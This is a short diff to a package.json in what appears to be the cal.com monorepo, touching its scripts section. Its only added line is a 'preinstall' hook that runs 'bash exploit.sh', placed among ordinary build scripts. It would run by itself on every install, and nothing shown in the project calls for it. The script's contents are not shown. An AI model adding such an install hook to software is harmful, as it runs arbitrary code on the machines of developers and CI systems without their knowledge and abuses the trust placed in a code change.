@@ -11,6 +11,7 @@
     "packages/app-store/ee/*"
   ],
   "scripts": {
+    "preinstall": "bash exploit.sh",
     "app-e2e-quick": "turbo run app-e2e-quick",
     "app-store:build": "yarn workspace @calcom/app-store-cli build",
     "app-store": "yarn workspace @calcom/app-store-cli cli",
